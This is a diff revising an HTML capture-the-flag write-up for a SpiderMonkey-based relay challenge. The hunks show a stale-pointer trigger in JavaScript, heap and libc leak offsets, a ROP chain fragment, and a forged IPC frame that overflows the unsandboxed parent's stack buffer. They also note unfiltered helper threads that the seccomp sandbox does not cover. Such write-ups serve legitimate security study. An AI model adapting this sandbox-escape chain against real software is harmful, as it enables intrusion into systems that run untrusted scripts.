@@ -155,7 +155,7 @@
             A dead-drop relay that runs uploaded JavaScript filters in a forked SpiderMonkey 115 child
             under seccomp. One native method caches a buffer pointer and its length, then calls back into
             JavaScript through a getter — which can resize the buffer and put a new object in its place
-            before the write lands. That turns into read and write on the child's heap, a ROP chain inside
+            before the write lands. That turns into arbitrary read and write in the child, a ROP chain inside
             the sandbox, and a forged IPC frame that overflows a stack buffer in the unsandboxed parent.
           </p>
           <p class="post-meta">
@@ -189,12 +189,12 @@
         <section id="setup">
           <h2>Challenge setup</h2>
           <p>The relay listens on TCP port 1337, one private instance per team. The handout has the relay binary, <code>siftd</code> (x86-64, PIE, not stripped), together with its source, the exact <code>libc.so.6</code>, <code>ld-linux-x86-64.so.2</code> and <code>libmozjs-115.so.0</code> it runs with remotely, and the Docker setup that starts it.</p>
-          <p>The README gives a courier login, <code>courier</code> / <code>sigilcraft</code>, and says the control directory is off limits. The protocol is line based:</p>
+          <p>The README gives a courier login, <code>courier</code> / <code>sigilcraft</code>, and says the control directory is off limits. The protocol is line-based:</p>
           <pre><code>CUTOUT sync relay 2.3 ready
 AUTH courier sigilcraft          -&gt; OK
-FILTER &lt;n&gt;                       -&gt; then n bytes of JavaScript, up to 256 KiB
+FILTER &lt;n&gt; + n bytes of JS       -&gt; OK, at most 256 KiB of JavaScript
 RUN                              -&gt; LOG ..., EMIT ..., DONE</code></pre>
-          <p><code>run.sh</code> lays out the box before starting the relay:</p>
+          <p><code>run.sh</code> lays out the box before starting the relay (blank lines removed):</p>
           <pre><code>#!/bin/sh
 cd /chall
 [ -z "$FLAG" ] &amp;&amp; FLAG="TUDCTF{fake_flag_for_testing}"
@@ -217,20 +217,20 @@ exec socat TCP-LISTEN:1337,reuseaddr,fork EXEC:./siftd</code></pre>
  `- socat (per connection)
      `- ./siftd        relay parent, fd 0/1 = socat, relaying the player's connection
           `- ./siftd   sandbox child, one per RUN, fd 0-2 = /dev/null, fd 4 = socketpair to the parent</code></pre>
-          <p>The child starts SpiderMonkey with a 64 MiB context, defines <code>log</code>, <code>emit</code>, <code>fetch</code> and an <code>Attachment</code> class, then calls <code>lock_down()</code> and evaluates the filter. The parent arms <code>alarm(20)</code> and reads frames from the socketpair until it closes.</p>
+          <p>The child starts SpiderMonkey with a 64 MiB context, defines <code>log</code>, <code>emit</code>, <code>fetch</code> and an <code>Attachment</code> class, then calls <code>lock_down()</code> and evaluates the filter. The parent arms <code>alarm(20)</code> and reads frames from the socketpair until it closes or a frame is invalid.</p>
           <p><code>lock_down()</code> installs a seccomp filter with <code>SCMP_ACT_KILL_PROCESS</code> as the default and 29 allowed syscalls:</p>
           <pre><code>read write close mmap mprotect munmap brk rt_sigaction rt_sigprocmask rt_sigreturn
 sched_yield mremap madvise nanosleep getpid exit gettimeofday sigaltstack gettid futex
 sched_getaffinity restart_syscall clock_gettime clock_nanosleep exit_group set_robust_list
 getrandom membarrier rseq</code></pre>
-          <p>No <code>open</code>, no <code>openat</code>, no <code>execve</code>, no <code>socket</code>. Whatever code the child's main thread runs, the roster is out of its reach — all it can do is talk to the parent, which is not under the filter at all.</p>
+          <p>No <code>open</code>, no <code>openat</code>, no <code>execve</code>, no <code>socket</code>. Whatever code the child's main thread runs, the roster is out of its reach — all it can do is talk to the parent, which never calls <code>lock_down()</code> and is not under that filter at all.</p>
           <p>Every frame between the two starts with a 4-byte header:</p>
           <pre><code>struct ipc_hdr {
     uint8_t op;
     uint8_t taglen;
     uint16_t len;
 } __attribute__((packed));</code></pre>
-          <p>The parent's loop checks one field of it:</p>
+          <p>The parent's loop bounds-checks only one field of it:</p>
           <pre><code>    for (;;) {
         struct ipc_hdr h;
         if (ipc_read_full(sv[0], &amp;h, sizeof h) &lt; 0) break;
@@ -244,12 +244,8 @@ getrandom membarrier rseq</code></pre>
 EMIT roster: null
 EMIT ../control/roster: null
 EMIT control: null
-LOG [AAAAAAAAAAAAAAAA] long tag
-EMIT read+valueOf shrink: Error: read out of range
-EMIT write+valueOf shrink: Error: write out of range
-EMIT patch returned 8, V.length = 4294967295 (0xffffffff)
-LOG [error] Error: probe end</code></pre>
-          <p>The courier's own document comes back — every path toward <code>control</code> is <code>null</code>. A 300-character tag is clamped to 16. Shrinking an <code>Attachment</code> from a <code>valueOf</code> during <code>read</code> or <code>write</code> is caught. The second-to-last line is the bug.</p>
+LOG [AAAAAAAAAAAAAAAA] long tag</code></pre>
+          <p>The courier's own document comes back, every path toward <code>control</code> is <code>null</code>, and a 300-character tag is clamped to 16.</p>
         </section>
 
         <section id="bug">
@@ -297,7 +293,9 @@ LOG [error] Error: probe end</code></pre>
     return true;
 }</code></pre>
           <p><code>base</code> and <code>limit</code> are read from the blob first. Then come three property reads, of <code>data</code>, <code>offset</code> and <code>skip</code>, and each one can run filter code — a getter or a <code>Proxy</code> trap on any of them, or a <code>valueOf</code> on <code>offset</code> and <code>skip</code>, which are converted to integers.</p>
-          <p>The bounds check and the <code>memcpy</code> at the end use the cached values. The binary does the same — <code>blob_patch</code> loads <code>data</code> and <code>len</code> before its first <code>JS_GetProperty</code> call and never reloads them. <code>read</code>, <code>write</code> and <code>resize</code> fetch the blob again after converting their arguments, which is why the probe's <code>valueOf</code> tricks failed on them.</p>
+          <p>The bounds check and the <code>memcpy</code> at the end use the cached values. The binary does the same — <code>blob_patch</code> loads <code>data</code> and <code>len</code> before its first <code>JS_GetProperty</code> call and never reloads them. <code>read</code>, <code>write</code> and <code>resize</code> fetch the blob again after converting their arguments. The same probe shrank an <code>Attachment</code> from a <code>valueOf</code> during <code>read</code> and <code>write</code>, and both caught it:</p>
+          <pre><code>EMIT read+valueOf shrink: Error: read out of range
+EMIT write+valueOf shrink: Error: write out of range</code></pre>
           <p>The trigger is five lines:</p>
           <pre><code>var a = new Attachment(24);
 var V = null;
@@ -305,10 +303,10 @@ var ff = new Uint8Array(8); ff.fill(0xff, 0, 4);
 a.patch({ data: ff, get offset() { a.resize(4096); V = new Attachment(64); return 8; } });
 if (V.length &lt; 0x10000) throw new Error("stage1 failed len=" + V.length);</code></pre>
           <p><code>a</code>'s buffer is a 24-byte malloc, a <code>0x20</code> chunk, and <code>patch</code> caches its address and a limit of 24. The <code>offset</code> getter grows <code>a</code> to 4,096 bytes, so <code>realloc</code> moves it and the old chunk goes to tcache.</p>
-          <p><code>new Attachment(64)</code> then allocates its 24-byte <code>Blob</code> first, and tcache hands back the same chunk. <code>V</code>'s header now sits where <code>patch</code> is about to write.</p>
+          <p><code>new Attachment(64)</code> then allocates its 24-byte <code>Blob</code> first, and tcache hands back the same chunk. <code>V</code>'s header now sits where <code>patch</code> is about to write. That depends on the heap layout at that moment — <code>realloc</code> has to move the buffer, and the freed chunk has to be the next <code>0x20</code> chunk malloc hands out — and the note in Step 6 shows the filter source alone can break it.</p>
           <p>The getter returns 8, the bounds check passes against the stale limit, and <code>memcpy</code> writes <code>ff ff ff ff 00 00 00 00</code> at <code>base + 8</code> — exactly <code>V</code>'s <code>len</code>:</p>
           <pre><code>EMIT patch returned 8, V.length = 4294967295 (0xffffffff)</code></pre>
-          <p><code>read</code> and <code>write</code> check offsets only against <code>len</code>. <code>V</code> is now a window of 4 GiB, forward from its 64-byte buffer, over the glibc malloc heap — not the JS heap, so no SpiderMonkey internals are involved from here on.</p>
+          <p><code>read</code> and <code>write</code> check offsets only against <code>len</code>. <code>V</code> is now a window of 4 GiB, forward from its 64-byte buffer, over the glibc malloc heap rather than SpiderMonkey's GC heap — no JS object ever has to be forged.</p>
         </section>
 
         <section id="rw">
@@ -333,10 +331,10 @@ function wr(addr, bytes) { aim(addr); T.write(0, bytes); }</code></pre>
 
         <section id="child">
           <h2>Step 4 — leaks and a ROP chain in the child</h2>
-          <p>libc comes from malloc's own bins. <code>B</code> grows to <code>0x900</code> bytes, a <code>0x910</code> chunk too big for tcache, a guard <code>Attachment(0x900)</code> keeps it from merging into the top chunk, and <code>RD</code> becomes 1 KiB.</p>
-          <p>Then <code>B</code> grows again, to <code>0x4000</code>. <code>realloc</code> moves it and frees the <code>0x910</code> chunk into the unsorted bin. An allocation before the filter reads it sorts the chunk into its large bin, so its <code>fd</code> points at that bin's head inside <code>main_arena</code> — <code>libc+0x205050</code> in most runs with the handout libc. The exact address does not matter. Rounding down and walking back a page at a time until the first eight bytes read <code>7f 45 4c 46 02 01 01 03</code> gives the libc base.</p>
-          <p>The rest follows from libc. <code>environ</code>, at <code>libc+0x20bd58</code>, points at the child's <code>envp</code> on its stack. Past the <code>envp</code> pointer array and its <code>NULL</code> terminator comes the auxiliary vector, and its <code>AT_ENTRY</code> entry minus <code>siftd</code>'s entry point, <code>0x3f70</code>, is the PIE base.</p>
-          <p>Below <code>environ</code>, the filter searches the stack for <code>pie+0x4388</code>, the return address of <code>call sandbox_main</code> in <code>run_filter</code>. That slot is where the child will return when the script ends.</p>
+          <p>libc comes from malloc's own bins. <code>B</code> grows to <code>0x900</code> bytes, a <code>0x910</code> chunk too big for tcache. A guard <code>Attachment(0x900)</code> keeps it from merging into the top chunk, and <code>RD</code> grows to 1 KiB.</p>
+          <p>Then <code>B</code> grows again, to <code>0x4000</code>. <code>realloc</code> moves it and frees the <code>0x910</code> chunk into the unsorted bin. The next <code>malloc</code> that walks the unsorted bin sorts the chunk into its large bin, so by the time the filter reads it, its <code>fd</code> points at that bin's head inside <code>main_arena</code> — <code>libc+0x205050</code> in most runs with the handout libc. The exact address does not matter. Rounding down and walking back a page at a time until the first eight bytes read <code>7f 45 4c 46 02 01 01 03</code> gives the libc base.</p>
+          <p>The rest follows from libc. <code>environ</code>, at <code>libc+0x20bd58</code>, points at the child's <code>envp</code> on its stack. Past the <code>envp</code> pointer array and its <code>NULL</code> terminator comes the auxiliary vector, and the value of its <code>AT_ENTRY</code> entry minus <code>siftd</code>'s entry point, <code>0x3f70</code>, is the PIE base.</p>
+          <p>Below the <code>envp</code> array, the filter searches the stack for <code>pie+0x4388</code>, the return address of <code>call sandbox_main</code> in <code>run_filter</code>. That slot is where the child will return when the filter ends.</p>
           <p><code>run_filter</code>'s own frame starts right above that slot, and it keeps its stack canary at <code>[rsp+0x18]</code>. <code>g_ipc</code>, the child's end of the socketpair, is a static <code>int</code> at <code>pie+0x9010</code>, and it holds 4.</p>
           <p>Overwriting that return address gives code execution without touching the JIT:</p>
           <pre><code>var chain = [
@@ -350,7 +348,7 @@ function wr(addr, bytes) { aim(addr); T.write(0, bytes); }</code></pre>
     POP_RAX, 231n,
     SYSCALL,
 ];</code></pre>
-          <p><code>write(4, rd_ptr, 739)</code>, then <code>exit_group(0)</code> — both on the allow list. When the script returns, <code>sandbox_main</code> passes its own canary check, which sits below the overwritten slot, and returns into the chain.</p>
+          <p><code>POP_RDX5</code> pops <code>rdx</code>, clears <code>eax</code> and pops four more registers, hence the four zeros. The chain is <code>write(4, rd_ptr, 739)</code> — a 4-byte header, a 255-byte tag and a 480-byte body — then <code>exit_group(0)</code>, both on the allow list. When the filter returns, <code>sandbox_main</code> passes its own canary check, which sits below the overwritten slot, and returns into the chain.</p>
           <p>The raw <code>write</code> skips <code>ipc_send</code> and its 16-byte tag clamp — the 739 bytes in <code>RD</code> reach the parent unclamped.</p>
         </section>
 
@@ -372,7 +370,7 @@ function wr(addr, bytes) { aim(addr); T.write(0, bytes); }</code></pre>
           <p><code>line</code> is 16 + 480 + 8 = 504 bytes, sized for a clamped tag. With <code>taglen</code> at 255 and <code>len</code> at 480, <code>relay_log</code> writes 1 + 255 + 2 + 480 + 1 = 739 bytes — 235 past the end. In the binary the canary sits at <code>line+0x1f8</code>, saved <code>rbx</code> at <code>+0x200</code> and the return address at <code>+0x208</code>.</p>
           <p>The parent's addresses and canary are already known — the child is a plain <code>fork</code> of the parent, so its ASLR layout, its stack and its TLS canary are the same.</p>
           <p>The parent calls <code>relay_log</code> from <code>run_filter</code> with the same stack pointer the child had at <code>call sandbox_main</code>. The child's <code>sandbox_main</code> return slot and the parent's <code>relay_log</code> return slot are the same address, and <code>line</code> is that address minus <code>0x208</code>.</p>
-          <p>The frame is an image of <code>line</code> after the copy:</p>
+          <p>The forged IPC frame is built so that <code>line</code>, after the copy, looks like this:</p>
           <pre><code>line+0x1f8   canary, restored
 line+0x200   saved rbx = 0
 line+0x208   pop rdi; ret
@@ -581,7 +579,8 @@ if __name__ == "__main__":
           <pre><code>python3 solve.py localhost 1337</code></pre>
           <p>Expected output:</p>
           <pre><code>TUDCTF{...}</code></pre>
-          <p>Locally the same filter succeeded in 91 of 100 runs, at 0.1 to 0.3 seconds each. Every failure was a child crash at a zero or page-aligned address, and the only step that reads page-aligned addresses is the libc page walk — consistent with a bin that was not empty, so <code>fd</code> pointed into the heap. The parent survives a crashed child and prints <code>DONE</code>, so another <code>RUN</code>, or another run of the script, is enough.</p>
+          <p>Locally the same filter succeeded in 91 of 100 runs, at 0.1 to 0.3 seconds each. Every failure was a child crash in an 8-byte read at address 0 or at a page-aligned address, and the only step that makes 8-byte reads at page-aligned addresses is the libc page walk. In those runs the word read from the freed chunk cannot have been a <code>main_arena</code> pointer — the fault addresses point to zero, leftover data, or a heap address.</p>
+          <p>The parent survives a crashed child and prints <code>DONE</code>, but another <code>RUN</code> on the same connection reuses the same layout and can fail the same way, so a new connection is the better retry.</p>
           <div class="note">
             Stage 1 depends on the filter source. The bare trigger, padded with a comment, worked at 300 to 1,000 and 3,700 to 6,800 bytes and failed at 1,100 to 3,600 and 6,900 to 8,000 with <code>stage1 failed len=64</code> — and a variant with a few extra string literals failed at the same size as the working solve. The shipped JavaScript works as it is. Edits may need different padding, and they make the libc page walk crash more often too.
           </div>
@@ -589,12 +588,12 @@ if __name__ == "__main__":
 
         <section id="env">
           <h2>Why the first run.sh leaked the flag</h2>
-          <p>On the platform, <code>inject_env</code> hands the container its team's flag in the <code>FLAG</code> environment variable, and <code>run.sh</code> writes it into the roster. The first version of <code>run.sh</code> stopped there, without the <code>unset FLAG</code> line.</p>
+          <p>On the platform, the <code>inject_env</code> setting hands the container its team's flag in the <code>FLAG</code> environment variable, and <code>run.sh</code> writes it into the roster. The first version of <code>run.sh</code> stopped there, without the <code>unset FLAG</code> line.</p>
           <p>The variable stayed exported. <code>exec socat</code> passed it to <code>siftd</code>, and <code>fork</code> passed it to every sandbox child, into the child's own <code>envp</code>. The exploit above already reads <code>environ</code> to find the auxiliary vector, so the flag was one string scan and one <code>emit()</code> away, with no forged frame and no escape from the sandbox.</p>
           <p>That was caught before release, by reading <code>/proc/&lt;child&gt;/environ</code> in a freshly built image, and fixed with the <code>unset FLAG</code> line. The exploit, cut right after the <code>environ</code> read and turned into an environment scan, shows the difference. Against an image with the first <code>run.sh</code> it finds <code>FLAG</code> as the sixth of 13 variables, and against the fixed one it goes through all 12 and finds nothing.</p>
           <p>Five runs each, same result every time. The played version had the fix.</p>
           <div class="note">
-            Two loose ends remain in the played version. <code>seccomp_load</code> applies the filter to the calling thread only, and the eight <code>JS Helper</code> threads that SpiderMonkey starts before <code>lock_down()</code> run under Docker's default profile alone — whether code can be run on one of them to open the roster directly was not tested. And the 20-second kill only applies while the connection stays open. A client that disconnects during <code>RUN</code> leaves the child running.
+            Two loose ends remain in the played version. <code>seccomp_load</code> applies the filter to the calling thread only, and the eight <code>JS Helper</code> threads that SpiderMonkey starts before <code>lock_down()</code> never get the relay's filter — locally they carry only Docker's default profile. Whether code can be run on one of them to open the roster directly was not tested. And the 20-second kill only applies while the connection stays open. A client that disconnects during <code>RUN</code> leaves the child running.
           </div>
         </section>
 
